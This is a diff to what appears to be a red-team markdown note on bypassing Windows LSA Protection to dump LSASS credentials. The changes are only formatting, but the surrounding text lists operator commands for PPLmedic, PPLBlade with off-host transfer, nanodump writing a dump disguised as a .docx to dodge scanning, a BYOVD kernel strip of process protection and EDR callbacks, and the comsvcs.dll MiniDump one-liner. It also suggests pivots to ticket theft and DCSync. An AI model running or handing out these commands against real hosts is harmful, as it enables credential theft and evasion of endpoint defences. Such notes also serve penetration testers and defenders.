@@ -17,11 +17,13 @@ an **ELAM** driver that certifies the signer.
 reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL      # 1/2 = LSA Protection on
 # Live protection level (Process Hacker / Process Explorer 'Protection' column), or:
 ```
+
 `scripts/Get-ProcessMitigationMap.ps1` flags which processes are protected and at what level.
 
 ## Bypass Techniques
 
 ### 1. PPLmedic — userland-only PPL dump (itm4n)
+
 A pure-userland exploit chain (no vulnerable driver) that abuses logic in PPL-loadable code paths
 to read the memory of an arbitrary PPL, including LSASS, on supported builds. Quietest option —
 no Sysmon-6 driver-load IOC, no service registry key.
@@ -32,6 +34,7 @@ PPLmedic.exe dump <lsass_pid> C:\Windows\Temp\out.dmp
 ```
 
 ### 2. PPLBlade — protected-process dumper with obfuscated/remote output
+
 Dumps a protected process and avoids the obvious on-disk minidump IOC by obfuscating the dump and
 optionally transferring it off-host instead of writing a `.dmp`.
 ```bash
@@ -41,6 +44,7 @@ PPLBlade.exe --mode dump --name lsass.exe --handle procexp ^
 ```
 
 ### 3. nanodump — minimal-footprint LSASS dump (Fortra/Cobalt Strike)
+
 Creates a minidump using direct/indirect syscalls and writes an invalid-signature dump (restore
 offline) to dodge signature/heuristic scanning of the dump file. Pair with an ASR-excluded path
 (see asr-amsi-etw-blinding.md) if the LSASS ASR rule is on.
@@ -50,6 +54,7 @@ nanodump.x64.exe --write C:\Windows\Temp\report.docx --valid   # or omit --valid
 ```
 
 ### 4. BYOVD PPL kill / strip (kernel)
+
 With a kernel R/W primitive from a vulnerable signed driver (see byovd-vbs-hvci.md), zero the
 target's `EPROCESS.Protection` byte (now it's an unprotected process you can open and dump/kill),
 or remove the EDR's process from kernel callback notification.
@@ -63,12 +68,14 @@ Tools that wrap this: PPLKiller (RedCursor), EDRSandblast (wavestone-cdt) and it
 (gabriellandau) which also nukes kernel callbacks / ETW-TI.
 
 ### 5. Legacy LOLBin dump (now heavily monitored — historical)
+
 ```cmd
 rundll32 C:\Windows\System32\comsvcs.dll, MiniDump <lsass_pid> C:\Temp\d.bin full
 ```
 Flagged by virtually every EDR and the LSASS ASR rule; included for completeness, not stealth.
 
 ## Credential Guard reality
+
 If **Credential Guard** (VBS, VTL1) is on, LSASS secrets live in the isolated `LsaIso` enclave —
 even a perfect LSASS dump yields no plaintext/NTLM for protected creds. Pivot to: Kerberos ticket
 theft (tickets are still in VTL0 / `lsass` working set), DCSync (replication rights), DPAPI abuse,
@@ -119,8 +126,8 @@ Driver List.
 ## References
 
 - itm4n — *PPLmedic* (userland PPL dump chain): https://github.com/itm4n/PPLmedic
-- itm4n — *PPLdump* (userland PPL dump via privileged-process abuse): https://github.com/itm4n/PPLdump
-- tastypepperoni — *PPLBlade* (obfuscated/remote protected-process dumper): https://github.com/tastypepperoni/PPLBlade
+- itm4n — *PPLdump* (userland PPL dump via privileged-process abuse): <https://github.com/itm4n/PPLdump>
+- tastypepperoni — *PPLBlade* (obfuscated/remote protected-process dumper): <https://github.com/tastypepperoni/PPLBlade>
 - Fortra — *nanodump* (minimal-footprint LSASS dumper / BOF): https://github.com/fortra/nanodump
 - RedCursor — *PPLKiller* (LSA Protection bypass via driver): https://github.com/RedCursorSecurityConsulting/PPLKiller
 - wavestone-cdt — *EDRSandblast* (BYOVD: kill callbacks, ETW-TI, PP/PPL): https://github.com/wavestone-cdt/EDRSandblast
